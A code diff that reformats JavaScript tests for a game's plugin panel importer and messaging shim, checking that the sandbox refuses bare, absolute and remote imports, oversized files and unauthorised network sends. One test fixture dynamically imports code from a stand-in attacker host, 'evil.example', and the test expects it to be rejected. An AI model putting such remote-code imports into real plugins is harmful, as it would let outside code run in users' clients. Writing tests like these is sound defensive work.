@@ -10,7 +10,13 @@ import { fileURLToPath } from 'node:url';
 import { parse } from 'acorn';
 import { installForgeShim } from '../../shared/plugins/forgePanel.js';
 import { hostState, hostWelcome, isMatchIntent } from '../../shared/plugins/ui.js';
-import { PANEL_FILE_MAX, PANEL_FILES_MAX, PANEL_TOTAL_MAX, planForgePanel, forgePanelPage } from '../../server/plugins/forgePanels.js';
+import {
+  PANEL_FILE_MAX,
+  PANEL_FILES_MAX,
+  PANEL_TOTAL_MAX,
+  planForgePanel,
+  forgePanelPage,
+} from '../../server/plugins/forgePanels.js';
 import { importForge, planForgeImport } from '../../server/plugins/forgeImport.js';
 import { readVanillaAssets } from '../../server/plugins/registry.js';
 
@@ -18,7 +24,12 @@ const ROOT = path.resolve(path.dirname(fileURLToPath(import.meta.url)), '..', '.
 const vanilla = readVanillaAssets(path.join(ROOT, 'data'));
 
 test('P9: result panels contain a horizontal scroll host for wide tables without widening narrow panels', () => {
-  const result = forgePanelPage({ slot: 'result.tab', title: 'Wide table', css: 'table{white-space:nowrap}', bundle: '' });
+  const result = forgePanelPage({
+    slot: 'result.tab',
+    title: 'Wide table',
+    css: 'table{white-space:nowrap}',
+    bundle: '',
+  });
   assert.match(result, /body class="sp-forge-result"/);
   assert.match(result, /body\.sp-forge-result > div\s*\{[^}]*max-width:\s*100%[^}]*overflow-x:\s*auto/);
   assert.doesNotMatch(result, /min-width:\s*\d+(?:px|rem)/);
@@ -35,7 +46,10 @@ function feedOf(opts) {
 
 test('the shim feeds seats, settle stats, latency and welcome, and refuses what it cannot provide', () => {
   const { api, feed, posts } = feedOf({
-    id: 'cap', slot: 'room.panel', marker: 'room', lang: 'zh',
+    id: 'cap',
+    slot: 'room.panel',
+    marker: 'room',
+    lang: 'zh',
     strings: { en: { '座位 {n}': 'seats {n}' } },
     declared: ['chess'],
     data: { chess: { id: 'a', n: 1 }, bonds: { id: 'no' } },
@@ -74,10 +88,15 @@ test('the shim feeds seats, settle stats, latency and welcome, and refuses what 
   assert.equal(feed.ctx.session.setPref('nope', 'y'.repeat(4097)), false);
 
   let room = null;
-  feed.ctx.net.on('room.state', (msg) => { room = msg; });
-  feed.ctx.net.on('m.public', () => { throw new Error('econ must not be fed'); });
+  feed.ctx.net.on('room.state', (msg) => {
+    room = msg;
+  });
+  feed.ctx.net.on('m.public', () => {
+    throw new Error('econ must not be fed');
+  });
   api.apply(feed, {
-    v: 1, t: 'state',
+    v: 1,
+    t: 'state',
     public: { players: [{ playerId: 'p1', name: 'A' }] },
     private: { playerId: 'p1' },
     room: { seats: [{ seat: 0, playerId: 'p1', name: 'A' }, null, null, null], plugins: ['rose'] },
@@ -89,22 +108,45 @@ test('the shim feeds seats, settle stats, latency and welcome, and refuses what 
   assert.deepEqual(feed.ctx.me.room.mods, ['rose']);
 
   let result = null;
-  feed.ctx.net.on('m.result', (msg) => { result = msg; });
+  feed.ctx.net.on('m.result', (msg) => {
+    result = msg;
+  });
   api.apply(feed, { v: 1, t: 'result', result: { players: [{ playerId: 'p1', stats: { dmgDealt: 123456 } }] } });
   assert.equal(result.players[0].stats.dmgDealt, 123456);
 
-  api.apply(feed, { v: 1, t: 'net', status: 'reconnecting', attempt: 3, retryAt: 80, rtt: 41, lastError: { code: 'closed', text: 'bye' } });
-  assert.deepEqual(feed.ctx.net.status(), { status: 'reconnecting', attempt: 3, retryAt: 80, ping: 41, lastError: { code: 'closed', text: 'bye' } });
+  api.apply(feed, {
+    v: 1,
+    t: 'net',
+    status: 'reconnecting',
+    attempt: 3,
+    retryAt: 80,
+    rtt: 41,
+    lastError: { code: 'closed', text: 'bye' },
+  });
+  assert.deepEqual(feed.ctx.net.status(), {
+    status: 'reconnecting',
+    attempt: 3,
+    retryAt: 80,
+    ping: 41,
+    lastError: { code: 'closed', text: 'bye' },
+  });
   assert.equal(Object.prototype.hasOwnProperty.call(feed.ctx.net.status(), 'ping'), true);
 });
 
 test('a result marker paints .screen.result and never .st', () => {
   const classes = new Set();
   const list = {
-    add(...xs) { for (const c of xs) classes.add(c); },
-    remove(...xs) { for (const c of xs) classes.delete(c); },
+    add(...xs) {
+      for (const c of xs) classes.add(c);
+    },
+    remove(...xs) {
+      for (const c of xs) classes.delete(c);
+    },
   };
-  const { api, feed } = feedOf({ marker: 'result', doc: { documentElement: { classList: list }, body: { classList: list } } });
+  const { api, feed } = feedOf({
+    marker: 'result',
+    doc: { documentElement: { classList: list }, body: { classList: list } },
+  });
   api.apply(feed, { v: 1, t: 'result', result: { victory: true } });
   assert.equal(classes.has('screen'), true);
   assert.equal(classes.has('result'), true);
@@ -122,7 +164,15 @@ test('only the parent can queue feeds, start a panel or update a running panel',
   let mounts = 0;
   const parent = { postMessage() {} };
   const sibling = {};
-  const root = { parent, addEventListener: (_type, fn) => { receive = fn; }, __spForgeMount: () => { mounts += 1; } };
+  const root = {
+    parent,
+    addEventListener: (_type, fn) => {
+      receive = fn;
+    },
+    __spForgeMount: () => {
+      mounts += 1;
+    },
+  };
   const api = installForgeShim(root);
   api.boot({ slot: 'hud.right' });
   const deliver = (source, data) => receive({ source, origin: 'null', data });
@@ -150,10 +200,18 @@ test('only the parent can queue feeds, start a panel or update a running panel',
 });
 
 test('static i18n named and namespace bindings execute, unsupported exports refuse the copy', () => {
-  for (const [binding, call] of [['{ t as tr }', 'tr'], ['* as lang', 'lang.t']]) {
-    const plan = planForgePanel({ parse, entry: 'p.js', panel: {}, files: filesOf({
-      'p.js': `import ${binding} from '/shared/i18n.js'; export function mount(ctx){ctx.host.textContent=${call}('Room');}`,
-    }) });
+  for (const [binding, call] of [
+    ['{ t as tr }', 'tr'],
+    ['* as lang', 'lang.t'],
+  ]) {
+    const plan = planForgePanel({
+      parse,
+      entry: 'p.js',
+      panel: {},
+      files: filesOf({
+        'p.js': `import ${binding} from '/shared/i18n.js'; export function mount(ctx){ctx.host.textContent=${call}('Room');}`,
+      }),
+    });
     assert.equal(plan.ok, true, plan.surfaces.join(','));
     const realm = vm.createContext({ __spForge: { __t: (s) => `translated:${s}` } });
     vm.runInContext(plan.bundle, realm);
@@ -162,9 +220,14 @@ test('static i18n named and namespace bindings execute, unsupported exports refu
     assert.equal(host.textContent, 'translated:Room');
   }
   for (const binding of ['{ getLang }', 't', '{ t, setLang }']) {
-    const plan = planForgePanel({ parse, entry: 'p.js', panel: {}, files: filesOf({
-      'p.js': `import ${binding} from '/shared/i18n.js'; export function mount(ctx){ctx.host;}`,
-    }) });
+    const plan = planForgePanel({
+      parse,
+      entry: 'p.js',
+      panel: {},
+      files: filesOf({
+        'p.js': `import ${binding} from '/shared/i18n.js'; export function mount(ctx){ctx.host;}`,
+      }),
+    });
     assert.equal(plan.ok, false, binding);
     assert.ok(plan.surfaces.some((s) => s.startsWith('i18n:export:')));
   }
@@ -179,14 +242,27 @@ test('styles must be CSS and every unique asset counts toward the file cap', () 
     assert.ok(bad.surfaces.includes('style-type'));
   }
   const styles = Array.from({ length: PANEL_FILES_MAX - 1 }, (_, i) => `s${i}.css`);
-  const atCap = planForgePanel({ parse, entry: 'p.js', panel: { styles: [...styles, styles[0]] }, files: filesOf(files) });
+  const atCap = planForgePanel({
+    parse,
+    entry: 'p.js',
+    panel: { styles: [...styles, styles[0]] },
+    files: filesOf(files),
+  });
   assert.equal(atCap.ok, true);
   assert.equal(atCap.copies.length, PANEL_FILES_MAX);
-  const over = planForgePanel({ parse, entry: 'p.js', panel: { styles: [...styles, `s${PANEL_FILES_MAX - 1}.css`] }, files: filesOf(files) });
+  const over = planForgePanel({
+    parse,
+    entry: 'p.js',
+    panel: { styles: [...styles, `s${PANEL_FILES_MAX - 1}.css`] },
+    files: filesOf(files),
+  });
   assert.equal(over.ok, false);
   assert.ok(over.surfaces.includes('cap:count'));
   const assets = Object.fromEntries(styles.map((s) => [s.replace('.css', '.json'), '{}']));
-  assets['p.js'] = Object.keys(assets).map((s) => `import './${s}';`).join('') + "import './extra.json';export function mount(ctx){ctx.host;}";
+  assets['p.js'] =
+    Object.keys(assets)
+      .map((s) => `import './${s}';`)
+      .join('') + "import './extra.json';export function mount(ctx){ctx.host;}";
   assets['extra.json'] = '{}';
   const jsonOver = planForgePanel({ parse, entry: 'p.js', files: filesOf(assets) });
   assert.equal(jsonOver.ok, false);
@@ -197,16 +273,29 @@ for (const [name, source, surface] of [
   ['guest URL', 'new URLSearchParams(globalThis.location.search);', 'host-location'],
   ['desktop bridge', 'if (!globalThis.desktop) return {};', 'desktop'],
   ['host controller', 'globalThis.__controller = {start(){}};', 'host-controller'],
-  ['expanded capacity', 'const caps=[4,8,12,16,20]; const n=ctx.net.status()?.experimental?.playerCapacity;', 'room.capacity'],
-]) test(`a panel needing ${name} stays manual`, () => {
-  const plan = planForgeImport(filesOf({
-    'pack.json': JSON.stringify({ id: 'missing-input', name: name, version: '1.0.0', client: { panels: [{ id: 'p', slot: 'root.guide', module: 'p.js' }] } }),
-    'p.js': `export function mount(ctx){ctx.host;${source}}`,
-  }), { parse, dataDir: path.join(ROOT, 'data'), vanilla });
-  assert.equal(plan.meta.panels.filter((p) => p.copied).length, 0);
-  assert.equal(plan.meta.manualPanels.length, 1);
-  assert.ok(plan.meta.skipped.some((s) => s.surfaces?.includes(surface)));
-});
+  [
+    'expanded capacity',
+    'const caps=[4,8,12,16,20]; const n=ctx.net.status()?.experimental?.playerCapacity;',
+    'room.capacity',
+  ],
+])
+  test(`a panel needing ${name} stays manual`, () => {
+    const plan = planForgeImport(
+      filesOf({
+        'pack.json': JSON.stringify({
+          id: 'missing-input',
+          name: name,
+          version: '1.0.0',
+          client: { panels: [{ id: 'p', slot: 'root.guide', module: 'p.js' }] },
+        }),
+        'p.js': `export function mount(ctx){ctx.host;${source}}`,
+      }),
+      { parse, dataDir: path.join(ROOT, 'data'), vanilla },
+    );
+    assert.equal(plan.meta.panels.filter((p) => p.copied).length, 0);
+    assert.equal(plan.meta.manualPanels.length, 1);
+    assert.ok(plan.meta.skipped.some((s) => s.surfaces?.includes(surface)));
+  });
 
 test('room identity is sanitized, shortened and replaced or cleared with the room', () => {
   const { api, feed } = feedOf();
@@ -215,7 +304,11 @@ test('room identity is sanitized, shortened and replaced or cleared with the roo
   api.apply(feed, welcome);
   assert.equal(welcome.cs, cs);
   assert.equal(feed.ctx.net.welcome().mods.digest, '12345678');
-  const next = hostState({}, {}, { seats: [null, null, null, null], content: { cs: 'abcdef00'.repeat(8), plugins: [] } });
+  const next = hostState(
+    {},
+    {},
+    { seats: [null, null, null, null], content: { cs: 'abcdef00'.repeat(8), plugins: [] } },
+  );
   api.apply(feed, next);
   assert.equal(next.room.cs, 'abcdef00'.repeat(8));
   assert.equal(feed.ctx.net.welcome().mods.digest, 'abcdef00');
@@ -230,7 +323,9 @@ test('room identity is sanitized, shortened and replaced or cleared with the roo
 
 test('a relative closure is copied and a rejected specifier stays a skeleton', () => {
   const ok = planForgePanel({
-    parse, entry: 'ui/panel.js', panel: { slot: 'screen.game.hud' },
+    parse,
+    entry: 'ui/panel.js',
+    panel: { slot: 'screen.game.hud' },
     files: filesOf({
       'ui/panel.js': "import { n } from './b.js';\nexport function mount(ctx) { ctx.host.textContent = String(n); }\n",
       'ui/b.js': 'export const n = 2;\n',
@@ -243,30 +338,43 @@ test('a relative closure is copied and a rejected specifier stays a skeleton', (
   parse(ok.bundle, { ecmaVersion: 2022, sourceType: 'script' });
 
   const bare = planForgePanel({
-    parse, entry: 'ui/panel.js', panel: { slot: 'screen.game.hud' },
-    files: filesOf({ 'ui/panel.js': "import x from 'react';\nexport function mount(ctx) { ctx.host.textContent = x; }\n" }),
+    parse,
+    entry: 'ui/panel.js',
+    panel: { slot: 'screen.game.hud' },
+    files: filesOf({
+      'ui/panel.js': "import x from 'react';\nexport function mount(ctx) { ctx.host.textContent = x; }\n",
+    }),
   });
   assert.equal(bare.ok, false);
   assert.ok(bare.surfaces.some((s) => s.startsWith('import:react')));
 
   const remote = planForgePanel({
-    parse, entry: 'ui/panel.js', panel: {},
-    files: filesOf({ 'ui/panel.js': "export async function mount(ctx) { await import('https://evil.example/x.js'); ctx.host; }\n" }),
+    parse,
+    entry: 'ui/panel.js',
+    panel: {},
+    files: filesOf({
+      'ui/panel.js': "export async function mount(ctx) { await import('https://evil.example/x.js'); ctx.host; }\n",
+    }),
   });
   assert.equal(remote.ok, false);
   assert.ok(remote.surfaces.some((s) => s.includes('https://')));
 
   const abs = planForgePanel({
-    parse, entry: 'ui/panel.js', panel: {},
+    parse,
+    entry: 'ui/panel.js',
+    panel: {},
     files: filesOf({ 'ui/panel.js': "import x from '/abs.js';\nexport function mount(ctx) { ctx.host; return x; }\n" }),
   });
   assert.equal(abs.ok, false);
   assert.ok(abs.surfaces.some((s) => s.includes('/abs.js')));
 
   const i18n = planForgePanel({
-    parse, entry: 'ui/panel.js', panel: { slot: 'root.guide' },
+    parse,
+    entry: 'ui/panel.js',
+    panel: { slot: 'root.guide' },
     files: filesOf({
-      'ui/panel.js': "export async function mount(ctx) { const { t } = await import('/shared/i18n.js'); ctx.net.on('room.state', () => { ctx.host.textContent = t('座位'); }); }\n",
+      'ui/panel.js':
+        "export async function mount(ctx) { const { t } = await import('/shared/i18n.js'); ctx.net.on('room.state', () => { ctx.host.textContent = t('座位'); }); }\n",
     }),
   });
   assert.equal(i18n.ok, true, i18n.surfaces.join(','));
@@ -278,7 +386,9 @@ test('a relative closure is copied and a rejected specifier stays a skeleton', (
 test('caps and unsupported calls refuse the copy', () => {
   const big = 'a'.repeat(PANEL_FILE_MAX + 1);
   const over = planForgePanel({
-    parse, entry: 'ui/panel.js', panel: {},
+    parse,
+    entry: 'ui/panel.js',
+    panel: {},
     files: filesOf({ 'ui/panel.js': `${big}\nexport function mount(ctx) { ctx.host; }\n` }),
   });
   assert.equal(over.ok, false);
@@ -302,10 +412,12 @@ test('caps and unsupported calls refuse the copy', () => {
   const total = planForgePanel({ parse, entry: 'ui/panel.js', panel: {}, files: filesOf(heavy) });
   assert.equal(total.ok, false);
   assert.ok(total.surfaces.includes('cap:total'));
-  assert.ok([...heavy.values ? [] : Object.values(heavy)].join('').length > PANEL_TOTAL_MAX);
+  assert.ok([...(heavy.values ? [] : Object.values(heavy))].join('').length > PANEL_TOTAL_MAX);
 
   const send = planForgePanel({
-    parse, entry: 'ui/panel.js', panel: { messages: ['say'] },
+    parse,
+    entry: 'ui/panel.js',
+    panel: { messages: ['say'] },
     files: filesOf({ 'ui/panel.js': "export function mount(ctx) { ctx.net.send({ t: 'say' }); ctx.host; }\n" }),
   });
   assert.equal(send.ok, false);
@@ -333,12 +445,24 @@ test('skeletons and dropped server, host styles or messages report partial/manua
       ['messages', { client: { messages: ['say'] } }, 'export function mount(ctx){ctx.host;}'],
     ]) {
       const dir = path.join(parent, name);
-      const pack = { id: `probe-${name}`, name, version: '1.0.0', license: 'CC0-1.0', ...extra,
-        client: { ...extra.client, panels: [{ slot: 'screen.game.hud', module: 'p.js' }] } };
+      const pack = {
+        id: `probe-${name}`,
+        name,
+        version: '1.0.0',
+        license: 'CC0-1.0',
+        ...extra,
+        client: { ...extra.client, panels: [{ slot: 'screen.game.hud', module: 'p.js' }] },
+      };
       writePack(dir, pack, { 'p.js': source, 'server.mjs': 'throw new Error("must never run");' });
       for (const dryRun of [true, false]) {
         const out = path.join(parent, `out-${name}-${dryRun}`);
-        const got = await importForge(dir, { pluginsDir: out, root: ROOT, dataDir: path.join(ROOT, 'data'), vanilla, dryRun });
+        const got = await importForge(dir, {
+          pluginsDir: out,
+          root: ROOT,
+          dataDir: path.join(ROOT, 'data'),
+          vanilla,
+          dryRun,
+        });
         assert.equal(got.ok, true, got.markdown);
         assert.equal(got.report.partial, true, name);
         assert.equal(got.report.needsManualAdaptation, true, name);
@@ -348,7 +472,9 @@ test('skeletons and dropped server, host styles or messages report partial/manua
         assert.equal(got.report.dropped?.panels || 0, name === 'skeleton' ? 1 : 0);
       }
     }
-  } finally { fs.rmSync(parent, { recursive: true, force: true }); }
+  } finally {
+    fs.rmSync(parent, { recursive: true, force: true });
+  }
 });
 
 test('import copies a supported panel, keeps a skeleton for send, and tabs a second copy', async () => {
@@ -356,58 +482,109 @@ test('import copies a supported panel, keeps a skeleton for send, and tabs a sec
   const opts = { pluginsDir: parent, root: ROOT, dataDir: path.join(ROOT, 'data'), vanilla, dryRun: true };
   try {
     const guide = path.join(parent, 'guide');
-    writePack(guide, {
-      id: 'seat-count', name: 'Seats', version: '1.0.0', license: 'CC0-1.0', content: [],
-      i18n: { en: 'i18n/en.json' },
-      client: { panels: [{ id: 'seats', name: 'Seats', slot: 'root.guide', module: 'ui/panel.js' }] },
-    }, {
-      'ui/panel.js': "export async function mount(ctx) { const { t } = await import('/shared/i18n.js'); ctx.net.on('room.state', (room) => { ctx.host.textContent = t('座位') + room.seats.length; }); }\n",
-      'i18n/en.json': JSON.stringify({ 座位: 'seats' }),
-    });
+    writePack(
+      guide,
+      {
+        id: 'seat-count',
+        name: 'Seats',
+        version: '1.0.0',
+        license: 'CC0-1.0',
+        content: [],
+        i18n: { en: 'i18n/en.json' },
+        client: { panels: [{ id: 'seats', name: 'Seats', slot: 'root.guide', module: 'ui/panel.js' }] },
+      },
+      {
+        'ui/panel.js':
+          "export async function mount(ctx) { const { t } = await import('/shared/i18n.js'); ctx.net.on('room.state', (room) => { ctx.host.textContent = t('座位') + room.seats.length; }); }\n",
+        'i18n/en.json': JSON.stringify({ 座位: 'seats' }),
+      },
+    );
     const got = await importForge(guide, opts);
     assert.equal(got.ok, true, got.markdown);
-    assert.equal(got.report.skipped.some((s) => s.code === 'PLUGIN_FORGE_PANEL_SCRIPT'), false);
+    assert.equal(
+      got.report.skipped.some((s) => s.code === 'PLUGIN_FORGE_PANEL_SCRIPT'),
+      false,
+    );
     assert.equal(got.report.needsManualAdaptation, false);
     const ui = got.report.products.filter((p) => p.class === 'ui');
     assert.equal(ui.length, 1);
     assert.match(ui[0].imported[0], /room\.panel/);
-    assert.equal(got.report.products.some((p) => p.class === 'lang'), true);
+    assert.equal(
+      got.report.products.some((p) => p.class === 'lang'),
+      true,
+    );
 
     const send = path.join(parent, 'send');
-    writePack(send, {
-      id: 'say-box', name: 'Say', version: '1.0.0', license: 'CC0-1.0', content: [],
-      client: { panels: [{ id: 'say', name: 'Say', slot: 'screen.game.hud', module: 'ui/panel.js', messages: ['say'] }] },
-    }, { 'ui/panel.js': "export function mount(ctx) { ctx.net.send({ t: 'say' }); }\n" });
+    writePack(
+      send,
+      {
+        id: 'say-box',
+        name: 'Say',
+        version: '1.0.0',
+        license: 'CC0-1.0',
+        content: [],
+        client: {
+          panels: [{ id: 'say', name: 'Say', slot: 'screen.game.hud', module: 'ui/panel.js', messages: ['say'] }],
+        },
+      },
+      { 'ui/panel.js': "export function mount(ctx) { ctx.net.send({ t: 'say' }); }\n" },
+    );
     const skipped = await importForge(send, opts);
     assert.equal(skipped.ok, true, skipped.markdown);
     const row = skipped.report.skipped.find((s) => s.code === 'PLUGIN_FORGE_PANEL_SCRIPT');
     assert.ok(row);
     assert.match(row.zh, /没有复制/);
     assert.ok(row.surfaces.includes('send'));
-    assert.equal(skipped.report.products.some((p) => p.class === 'ui'), true);
+    assert.equal(
+      skipped.report.products.some((p) => p.class === 'ui'),
+      true,
+    );
 
     const wrap = path.join(parent, 'wrap');
-    writePack(wrap, {
-      id: 'wrap-box', name: 'Wrap', version: '1.0.0', license: 'CC0-1.0', content: [],
-      client: { panels: [{ id: 'card', name: 'Card', slot: 'screen.game.hud', module: 'ui/panel.js', wraps: 'shop' }] },
-    }, { 'ui/panel.js': "export function mount(ctx) { ctx.host.textContent = 'x'; }\n" });
+    writePack(
+      wrap,
+      {
+        id: 'wrap-box',
+        name: 'Wrap',
+        version: '1.0.0',
+        license: 'CC0-1.0',
+        content: [],
+        client: {
+          panels: [{ id: 'card', name: 'Card', slot: 'screen.game.hud', module: 'ui/panel.js', wraps: 'shop' }],
+        },
+      },
+      { 'ui/panel.js': "export function mount(ctx) { ctx.host.textContent = 'x'; }\n" },
+    );
     const wrapped = await importForge(wrap, opts);
     assert.equal(wrapped.ok, true, wrapped.markdown);
     assert.equal(wrapped.report.needsManualAdaptation, true);
-    assert.equal(wrapped.report.products.some((p) => p.class === 'ui'), false);
+    assert.equal(
+      wrapped.report.products.some((p) => p.class === 'ui'),
+      false,
+    );
     assert.ok(wrapped.report.skipped.some((s) => s.code === 'PLUGIN_FORGE_MOUNT'));
 
     const two = path.join(parent, 'two');
-    writePack(two, {
-      id: 'two-panels', name: 'Two', version: '1.0.0', license: 'CC0-1.0', content: [],
-      client: { panels: [
-        { id: 'a', name: 'A', slot: 'root.overlays', module: 'a.js' },
-        { id: 'b', name: 'B', slot: 'root.overlays', module: 'b.js' },
-      ] },
-    }, {
-      'a.js': "export function mount(ctx) { ctx.host.textContent = 'a'; }\n",
-      'b.js': "export function mount(ctx) { ctx.host.textContent = 'b'; }\n",
-    });
+    writePack(
+      two,
+      {
+        id: 'two-panels',
+        name: 'Two',
+        version: '1.0.0',
+        license: 'CC0-1.0',
+        content: [],
+        client: {
+          panels: [
+            { id: 'a', name: 'A', slot: 'root.overlays', module: 'a.js' },
+            { id: 'b', name: 'B', slot: 'root.overlays', module: 'b.js' },
+          ],
+        },
+      },
+      {
+        'a.js': "export function mount(ctx) { ctx.host.textContent = 'a'; }\n",
+        'b.js': "export function mount(ctx) { ctx.host.textContent = 'b'; }\n",
+      },
+    );
     const both = await importForge(two, opts);
     assert.equal(both.ok, true, both.markdown);
     const uis = both.report.products.filter((p) => p.class === 'ui');
